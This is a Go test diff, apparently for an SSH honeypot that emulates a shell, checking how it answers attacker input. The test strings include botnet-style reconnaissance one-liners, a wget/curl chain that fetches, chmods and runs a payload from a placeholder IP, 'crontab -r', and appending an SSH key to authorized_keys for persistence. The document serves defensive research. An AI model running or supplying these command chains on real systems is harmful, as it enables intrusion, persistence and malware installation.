@@ -104,6 +104,70 @@ func TestEmulateCommand(t *testing.T) {
 	if got := EmulateCommand("dd bs=52 count=1 if=/bin/ls || /bin/busybox cat /bin/ls || while read i; do printf $i; done < /bin/ls", "bot", "box", p); strings.Contains(got, "command not found") || !strings.HasPrefix(got, "\x7fELF") {
 		t.Errorf("dd fallback chain = %q", got)
 	}
+	subshell := `(uname; uname -m; cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9}'; free -m | grep Mem | awk '{print $2,$3,$4,$5,$6,$7}'; cat /proc/cpuinfo | grep model | grep name | wc -l) | tr '\n' ' '`
+	if got := EmulateCommand(subshell, "bot", "box", p); strings.Contains(got, "command not found") || !strings.Contains(got, "x86_64") || strings.Contains(got, "\n") {
+		t.Errorf("subshell pipeline = %q", got)
+	}
+	if got := EmulateCommand(`lscpu | egrep "Model name:" | cut -d ' ' -f 14-`, "bot", "box", p); !strings.Contains(got, p.CPUModel) || strings.TrimSpace(got) == "Model" {
+		t.Errorf("lscpu cut = %q", got)
+	}
+	if got := EmulateCommand(`nvidia-smi -q | grep "Product Name" | wc -l | head -c 1`, "bot", "box", p); got != "0" {
+		t.Errorf("nvidia non-gpu check = %q", got)
+	}
+	if got := EmulateCommand(`nvidia-smi -q | grep "Product Name"`, "bot", "box", nvidia); !strings.Contains(got, "Product Name") || !strings.Contains(got, "GTX 1080") {
+		t.Errorf("nvidia product name = %q", got)
+	}
+}
+
+type fakeDownloader struct {
+	calls     int
+	remoteIP  string
+	rawURL    string
+	suggested string
+	source    string
+	content   []byte
+	size      int64
+}
+
+func (f *fakeDownloader) Download(remoteIP, rawURL, suggestedName, source string) ([]byte, int64, error) {
+	f.calls++
+	f.remoteIP = remoteIP
+	f.rawURL = rawURL
+	f.suggested = suggestedName
+	f.source = source
+	return f.content, f.size, nil
+}
+
+func TestSessionDownloaderHook(t *testing.T) {
+	s := NewSession("bot", "box", personas[0])
+	dl := &fakeDownloader{content: []byte("\x7fELFreal-payload-preview"), size: 12345}
+	s.RemoteIP = "203.0.113.7"
+	s.Downloader = dl
+	out := s.Emulate("wget http://203.0.113.9:60430/i -O /tmp/x")
+	if dl.calls != 1 || dl.remoteIP != "203.0.113.7" || dl.rawURL != "http://203.0.113.9:60430/i" || dl.suggested != "/tmp/x" || dl.source != "wget" {
+		t.Fatalf("download call = %+v", dl)
+	}
+	if !strings.Contains(out, "Length: 12345") {
+		t.Fatalf("wget output = %q", out)
+	}
+	if got := s.Emulate("cat /tmp/x"); got != "\x7fELFreal-payload-preview" {
+		t.Fatalf("virtual downloaded file = %q", got)
+	}
+	if got := s.Emulate("wget -qO- http://203.0.113.9:60430/j"); got != "\x7fELFreal-payload-preview" {
+		t.Fatalf("wget -qO- output = %q", got)
+	}
+	if dl.calls != 2 || dl.suggested != "j" || dl.source != "wget" {
+		t.Fatalf("combined wget flags call = %+v", dl)
+	}
+	if got := s.Emulate("curl -sS -O http://203.0.113.9:60430/k"); got != "" {
+		t.Fatalf("curl quiet output = %q", got)
+	}
+	if dl.calls != 3 || dl.suggested != "k" || dl.source != "curl" {
+		t.Fatalf("curl call = %+v", dl)
+	}
+	if got := s.Emulate("cat k"); got != "\x7fELFreal-payload-preview" {
+		t.Fatalf("curl virtual file = %q", got)
+	}
 }
 
 func TestSessionVirtualFSAndState(t *testing.T) {
@@ -131,6 +195,7 @@ func TestSessionVirtualFSAndState(t *testing.T) {
 		{"start", ""},
 		{"config terminal", ""},
 		{"su", ""},
+		{"crontab -r", ""},
 		{"echo aGVsbG8= | base64 -d > /tmp/dec; cat /tmp/dec", "hello"},
 		{"cp /tmp/dec /tmp/copy; rm /tmp/dec; ls /tmp | grep copy", "copy\n"},
 		{"echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMockKeyMockKeyMockKeyMockKeyMockKeyMockKeyMockKey op@x' >> ~/.ssh/authorized_keys; cat ~/.ssh/authorized_keys", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMockKeyMockKeyMockKeyMockKeyMockKeyMockKeyMockKey op@x\n"},
@@ -143,6 +208,25 @@ func TestSessionVirtualFSAndState(t *testing.T) {
 	}
 	if got := s.Emulate(">/var/run/.x && test -f /var/run/.x && echo empty-ok"); got != "empty-ok\n" {
 		t.Fatalf("empty redirect file = %q", got)
+	}
+	s.WriteFile("/tmp/payload", "\x7fELF\x02\x01\x01\x00payload\x00binary", false)
+	if got := s.Emulate("chmod +x /tmp/payload; nohup /tmp/payload 1 2 3 &"); got != "" {
+		t.Fatalf("binary payload exec = %q", got)
+	}
+	if got := s.Emulate("cp /bin/ls /tmp/ls2; test -f /tmp/ls2 && echo copied"); got != "copied\n" {
+		t.Fatalf("cp builtin binary = %q", got)
+	}
+	if got := s.Emulate("dd bs=4 count=1 if=/tmp/ls2 | head -c 4"); got != "\x7fELF" {
+		t.Fatalf("copied binary magic = %q", got)
+	}
+	if got := s.Emulate("cd /tmp; rm -f i; wget http://203.0.113.9:55576/i; chmod 777 i || (cp /bin/ls ii; cat i>ii && rm i; cp ii i; rm ii); ./i; echo after"); !strings.Contains(got, "203.0.113.9:55576") || strings.Contains(got, ":80...") || strings.Contains(got, "command not found") || !strings.HasSuffix(got, "after\n") {
+		t.Fatalf("wget exploit chain = %q", got)
+	}
+	if got := s.Emulate("cd /tmp; head -c 4 i"); got != "\x7fELF" {
+		t.Fatalf("wget payload file = %q", got)
+	}
+	if got := s.Emulate("cd /tmp; rm -f j; curl -sS -O http://203.0.113.9:55577/j; test -f j && echo curl-saved"); got != "curl-saved\n" {
+		t.Fatalf("curl remote name = %q", got)
 	}
 	for _, st := range steps {
 		if got := s.Emulate(st.line); got != st.want {
